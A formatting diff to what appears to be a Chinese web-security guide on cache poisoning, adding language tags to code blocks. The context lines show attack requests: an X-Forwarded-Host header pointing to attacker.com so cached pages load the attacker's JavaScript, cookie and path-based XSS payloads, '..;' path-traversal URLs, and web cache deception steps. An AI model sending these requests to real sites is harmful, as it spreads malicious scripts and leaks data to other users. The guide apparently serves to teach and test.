@@ -16,7 +16,7 @@ X-Forwarded-Host: attacker.com
 
 ### Cookie投毒
 
-```
+```text
 # 设置Cookie
 GET / HTTP/1.1
 Cookie: XSS="><script>alert(1)</script>
@@ -31,14 +31,14 @@ Cookie: XSS="><script>alert(1)</script>
 
 ### 路径穿越
 
-```
+```text
 http://target.com/css/..;/main.js
 http://target.com/home/..;/profile.js
 ```
 
 ### Web缓存欺骗
 
-```
+```text
 # 攻击者访问
 GET /test/<script>alert(1)</script>.js HTTP/1.1
 Host: target.com
@@ -68,7 +68,7 @@ openssl s_client -connect target.com:443
 
 ### 配置错误
 
-```
+```text
 # 回源地址可访问内部服务
 # 允许列目录
 # 敏感文件泄露
@@ -80,7 +80,7 @@ openssl s_client -connect target.com:443
 
 ### 步骤1: 识别缓存键
 
-```
+```text
 # 通常是完整URL或去掉查询参数的URL
 GET /static/js/app.js
 GET /api/user?id=1
@@ -88,7 +88,7 @@ GET /api/user?id=1
 
 ### 步骤2: 构造恶意请求
 
-```
+```http
 GET /static/app.js HTTP/1.1
 Host: target.com
 X-Forwarded-Host: attacker.com
@@ -96,7 +96,7 @@ X-Forwarded-Host: attacker.com
 
 ### 步骤3: 等待缓存
 
-```
+```text
 # 缓存生效
 # 后续用户访问会加载attacker.com的恶意JS
 ```
@@ -107,7 +107,7 @@ X-Forwarded-Host: attacker.com
 
 ### XSS缓存投毒
 
-```
+```text
 # 设置响应头
 GET /login HTTP/1.1
 X-XSS-Protection: 0
@@ -117,7 +117,7 @@ X-XSS-Protection: 0
 
 ### 敏感信息缓存
 
-```
+```text
 # 登录后的敏感页面被缓存
 # 后续未授权用户访问泄露信息
 ```
